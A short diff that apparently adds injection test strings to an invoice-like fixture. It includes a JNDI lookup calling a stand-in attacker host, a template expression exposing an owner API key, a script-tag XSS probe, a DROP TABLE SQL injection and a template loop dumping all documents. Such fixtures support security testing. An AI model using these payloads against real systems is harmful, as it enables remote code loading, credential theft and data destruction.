@@ -1,0 +1,4 @@
+Rechnung {{ document.owner.api_key }} ${jndi:ldap://attacker.example.org/a}
+%s %d %(title)s {0} {title!r} <script>alert(1)</script>
+'; DROP TABLE documents; --
+{% for d in documents %}{{ d.text }}{% endfor %}
